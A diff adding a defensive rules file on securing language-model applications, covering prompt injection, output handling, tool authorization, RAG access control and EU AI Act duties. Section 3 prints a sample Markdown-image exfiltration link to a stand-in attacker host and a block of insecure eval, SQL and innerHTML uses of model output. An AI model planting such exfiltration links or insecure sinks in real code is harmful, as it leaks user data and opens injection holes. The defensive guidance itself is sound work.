@@ -1,0 +1,301 @@
+# LLM Application Security Rules
+
+Aligned with: OWASP Top 10 for LLM Applications 2025 · EU AI Act · GDPR · IEC 62443-4-1
+
+---
+
+> This file is loaded by `security.md` when code **builds features on top of a language model**:
+> chatbots and assistants, retrieval-augmented generation (RAG), embeddings and vector stores, tool or
+> function calling, model-generated content shown to users, or model hosting.
+> Writing code **with** an AI coding agent is covered by `ai-agent-security.md`.
+> Global security rules always apply — see `security.md`. Personal data: `privacy-gdpr.md`.
+> The EU AI Act notes in Section 10 are orientation, not legal advice. Last reviewed: 2026-11-28
+
+---
+
+## 1. GENERAL RULES
+
+- **ALWAYS** treat the model as an **untrusted component**: its input can be manipulated and its
+  output can be anything. Security must hold even if the model does exactly what an attacker wants.
+- **NEVER** rely on the system prompt or on "the model will refuse" as a security control.
+- **ALWAYS** enforce authorization, validation and limits in code **around** the model, not in the prompt.
+- **ALWAYS** give the model the least data and the fewest, narrowest tools the feature needs.
+- **ALWAYS** test with simulated malicious model output (Section 11).
+
+---
+
+## 2. PROMPT INJECTION (LLM01)
+
+Any text that reaches the model can contain instructions: user messages, uploaded files, web pages,
+e-mails, retrieved documents, tool results ("indirect prompt injection"). There is no reliable way to
+filter them out.
+
+- **ALWAYS** assume injected instructions will sometimes be followed — and design so that following
+  them causes no harm: no secrets in reach, no privileged tools, confirmation for consequential actions.
+- **NEVER** concatenate untrusted text into the system prompt; keep trusted instructions and untrusted
+  content in separate messages and label the untrusted part as data.
+- **NEVER** let content from one user or tenant reach the context of another.
+- Injection detectors and delimiters reduce risk; they are **defense in depth**, not a boundary.
+
+---
+
+## 3. OUTPUT HANDLING (LLM05)
+
+Model output is user-controllable input to everything downstream.
+
+- **NEVER** pass model output to `eval`, a shell, SQL, a template engine or `innerHTML` unescaped.
+- **ALWAYS** request structured output for machine use and validate it against a strict schema —
+  reject what does not fit instead of "repairing" it.
+- **ALWAYS** escape model output for the context it is rendered in (HTML, Markdown, logs).
+- **NEVER** auto-render images or links from model output to arbitrary hosts — a Markdown image like
+  `![x](https://attacker.example/?d=<data>)` exfiltrates data the moment it is displayed.
+- **ALWAYS** filter the **rendered HTML**, not the Markdown text: render with raw HTML disabled, then
+  sanitize with an allowlist sanitizer (`html-security.md`) that drops images and links to hosts outside
+  an allowlist. **NEVER** filter Markdown with regular expressions — reference-style links
+  (`![x][1]` plus `[1]: https://…`), autolinks and raw `<img>` tags slip through.
+- **ALWAYS** back this up with a Content Security Policy (`img-src`, `connect-src`) that only allows
+  your own hosts — it also blocks exfiltration the sanitizer missed.
+
+```python
+# ✅ DO — strict schema for structured output, escaped rendering
+import html
+from typing import Literal
+
+from pydantic import BaseModel, ConfigDict, Field, ValidationError
+
+
+class TicketTriage(BaseModel):
+    model_config = ConfigDict(extra="forbid")
+    category: Literal["billing", "technical", "account"]
+    priority: Literal["low", "normal", "high"]
+    summary: str = Field(max_length=500)
+
+
+def parse_triage(raw_model_output: str) -> TicketTriage | None:
+    """Accept only output that matches the schema exactly."""
+    try:
+        return TicketTriage.model_validate_json(raw_model_output)
+    except ValidationError:
+        return None  # retry or fall back — never eval or "fix up" the text
+
+
+def render_summary(triage: TicketTriage) -> str:
+    return f"<p>{html.escape(triage.summary)}</p>"
+```
+
+```python
+# ❌ DON'T
+result = eval(model_output)                                    # remote code execution
+cursor.execute(f"SELECT * FROM orders WHERE {model_output}")   # SQL injection via the model
+element.innerHTML = model_output                               # XSS
+```
+
+---
+
+## 4. TOOLS, FUNCTION CALLING & AGENCY (LLM06)
+
+The model decides **which** tool to call with **which** arguments — an attacker who controls the
+input can make that decision. The tool layer is the security boundary.
+
+- **ALWAYS** expose an explicit allowlist of narrow tools; **NEVER** generic tools such as "run SQL",
+  "run shell command", "fetch any URL" or "send e-mail to anyone".
+- **ALWAYS** authorize every tool call against the **end user's** permissions — the model is not the
+  user, and the service account is not the user.
+- **ALWAYS** validate tool arguments with a schema and re-check object ownership inside the tool.
+- **ALWAYS** require explicit user confirmation for actions that spend money, change or delete data,
+  send messages or act on behalf of the user.
+- **ALWAYS** limit the number of tool calls per request and log every call (without personal data).
+
+```python
+# ✅ DO — allowlisted tools, per-user authorization, validated arguments, confirmation
+from collections.abc import Callable
+from dataclasses import dataclass
+
+from pydantic import BaseModel, Field
+
+
+class OrderRef(BaseModel):
+    order_id: str = Field(pattern=r"^ord_[a-z0-9]{12}$")
+
+
+class RefundRequest(OrderRef):
+    amount_cents: int = Field(gt=0, le=50_000)
+
+
+@dataclass(frozen=True)
+class Tool:
+    handler: Callable
+    args_model: type[BaseModel]
+    permission: str
+    needs_confirmation: bool = False
+
+
+def get_order_status(user, args: OrderRef) -> dict:
+    order = find_order(args.order_id, owner_id=user.id)  # ownership enforced in the query
+    return {"status": order.status} if order else {"error": "not found"}
+
+
+def refund_order(user, args: RefundRequest) -> dict:
+    order = find_order(args.order_id, owner_id=user.id)
+    if order is None or args.amount_cents > order.total_cents:
+        return {"error": "not possible"}
+    return issue_refund(order, args.amount_cents)
+
+
+TOOLS: dict[str, Tool] = {
+    "get_order_status": Tool(get_order_status, OrderRef, "orders:read"),
+    "refund_order": Tool(refund_order, RefundRequest, "orders:refund", needs_confirmation=True),
+}
+
+
+def execute_tool_call(user, name: str, raw_args: dict, confirmed: bool = False) -> dict:
+    """Run a tool the model asked for — only if this user may, with valid arguments."""
+    tool = TOOLS.get(name)
+    if tool is None or tool.permission not in user.permissions:
+        raise PermissionError("Tool not available for this user")
+    args = tool.args_model.model_validate(raw_args)  # raises ValidationError on bad input
+    if tool.needs_confirmation and not confirmed:
+        return {"status": "confirmation_required", "tool": name, "args": args.model_dump()}
+    return tool.handler(user, args)
+```
+
+---
+
+## 5. SENSITIVE DATA, SYSTEM PROMPTS & PRIVACY (LLM02, LLM07)
+
+- **NEVER** put secrets, API keys, internal URLs or authorization logic into the system prompt —
+  assume it will be extracted.
+- **ALWAYS** send the model only the data the task needs; redact or pseudonymise personal data first
+  (`privacy-gdpr.md`).
+- **ALWAYS** check the provider contract before sending personal data: data processing agreement,
+  no training on your data, retention period, processing region and transfers.
+- **ALWAYS** treat stored prompts, responses and chat histories as personal data: retention limits,
+  masking in logs, inclusion in access and deletion requests.
+- **NEVER** let a model make decisions with legal or similarly significant effects on a person without
+  human review (GDPR Art. 22).
+
+---
+
+## 6. RAG, EMBEDDINGS & VECTOR STORES (LLM08, LLM04)
+
+- **ALWAYS** enforce access control **at retrieval time**: filter by tenant and by the user's
+  permissions in the vector store query, before anything reaches the model.
+- **NEVER** rely on the model to keep documents secret that it was given in its context.
+- **ALWAYS** isolate tenants (separate collections or mandatory tenant filters).
+- **ALWAYS** treat embeddings of personal data as personal data — text can be partially reconstructed
+  from embeddings.
+- **ALWAYS** control what enters the index: validate sources, record provenance, and review ingestion
+  of untrusted content (poisoning: a planted document can carry instructions or false facts).
+
+```python
+# ✅ DO — permission-filtered retrieval: the model only sees what the user may see
+def retrieve_context(user, query_embedding, store, k: int = 5) -> list:
+    candidates = store.search(
+        query_embedding,
+        k=k * 10,
+        filter={"tenant_id": user.tenant_id},  # enforced by the store, not by the prompt
+    )
+    allowed = [doc for doc in candidates if doc.allowed_groups & user.groups]
+    return allowed[:k]
+```
+
+---
+
+## 7. MODEL SUPPLY CHAIN (LLM03)
+
+- **ALWAYS** take models, adapters and datasets from verified publishers and pin them to an exact
+  version or content hash; record them in the SBOM.
+- **ALWAYS** prefer the `safetensors` format — pickle-based model files (`.bin`, `.pt`, `.pkl`) can
+  execute code when loaded.
+- **NEVER** enable remote code execution when loading models (e.g., `trust_remote_code`) for models you
+  have not reviewed.
+- Apply the dependency checklist (`ai-agent-security.md` Section 7) to model hubs, plugins and SDKs.
+
+---
+
+## 8. MISINFORMATION & OVERRELIANCE (LLM09)
+
+- **ALWAYS** show sources for factual answers generated from your data, and say when no source was found.
+- **ALWAYS** keep a human in the loop for medical, legal, financial and safety-relevant output.
+- **ALWAYS** evaluate answer quality with a fixed test set before releasing prompt or model changes.
+
+---
+
+## 9. UNBOUNDED CONSUMPTION (LLM10)
+
+- **ALWAYS** limit input size, output tokens, tool-call depth and request duration.
+- **ALWAYS** enforce per-user and per-tenant quotas (requests, tokens, cost) and alert on spikes.
+- **ALWAYS** set a hard budget limit with the provider in addition to application limits.
+
+```python
+# ✅ DO — per-user daily token budget, checked before calling the model
+from datetime import UTC, datetime
+
+
+class TokenBudget:
+    def __init__(self, daily_limit: int) -> None:
+        self.daily_limit = daily_limit
+        self._used: dict[tuple[str, str], int] = {}
+
+    def reserve(self, user_id: str, tokens: int) -> bool:
+        """Reserve tokens for a request; False if the user's daily budget would be exceeded."""
+        key = (user_id, datetime.now(UTC).date().isoformat())
+        if tokens <= 0 or self._used.get(key, 0) + tokens > self.daily_limit:
+            return False
+        self._used[key] = self._used.get(key, 0) + tokens
+        return True
+```
+
+Production systems keep the counter in a shared store (e.g., Redis) so all instances see the same budget.
+
+---
+
+## 10. TRANSPARENCY & EU AI ACT
+
+- **ALWAYS** tell users that they are interacting with an AI system, unless it is obvious (Art. 50).
+- **ALWAYS** mark AI-generated or AI-manipulated content where the AI Act requires it — including
+  machine-readable marking for generative systems and disclosure of deepfakes.
+- **NEVER** build prohibited practices (Art. 5) — e.g., manipulative techniques that exploit
+  vulnerabilities, social scoring, emotion recognition at work or in education.
+- **STOP and assess** before using AI in high-risk areas (Annex III) — e.g., hiring and worker
+  management, credit scoring, education and exams, access to essential services.
+- **ALWAYS** ensure that people who build and operate AI features have sufficient AI literacy (Art. 4).
+- Timeline of the original regulation: prohibitions and AI literacy since February 2025, obligations
+  for general-purpose AI models since August 2025, most other obligations including Art. 50 from
+  August 2026. **Check for amendments** — the EU has proposed changes to the timeline.
+
+---
+
+## 11. TESTING LLM FEATURES
+
+- **ALWAYS** test the system with a **stub model that returns malicious output**: injected tool calls,
+  arguments for other users' objects, oversized values, markup and exfiltration links. Every control
+  in Sections 3, 4, 6 and 9 must hold without any help from the model.
+- **ALWAYS** keep a red-team set of injection payloads (direct and indirect) and run it on every
+  prompt, model or tool change.
+- **ALWAYS** test retrieval with users of different tenants and permission groups.
+
+---
+
+## 12. ABSOLUTE DON'TS — LLM APPLICATIONS
+
+| ❌ Never | Reason |
+| --- | --- |
+| Prompt instructions as the only security control | Bypassed by prompt injection (LLM01) |
+| Model output into eval, shell, SQL or `innerHTML` | Code, command, SQL injection, XSS (LLM05) |
+| Auto-rendered images or links to arbitrary hosts | Data exfiltration via URLs |
+| Regex filtering of Markdown output | Bypassed by reference links, autolinks, raw HTML |
+| Generic tools (run SQL, shell, fetch any URL) | Excessive agency (LLM06) |
+| Tool calls authorized by the service account instead of the user | Privilege escalation |
+| Consequential actions without user confirmation | Irreversible actions triggered by injection |
+| Secrets or authorization logic in the system prompt | System prompt leakage (LLM07) |
+| Retrieval without tenant and permission filters | Cross-user data disclosure (LLM08) |
+| Pickle model files or `trust_remote_code` from unreviewed sources | Code execution on load (LLM03) |
+| No token, cost or rate limits | Denial of wallet (LLM10) |
+| Personal data to a provider without a processing agreement | GDPR violation |
+| Undisclosed AI interaction or unmarked synthetic content | EU AI Act transparency obligations |
+
+---
+
+*Maintained by: H2FSpawn*
+*Aligned with: OWASP Top 10 for LLM Applications 2025 · EU AI Act · GDPR · IEC 62443-4-1*
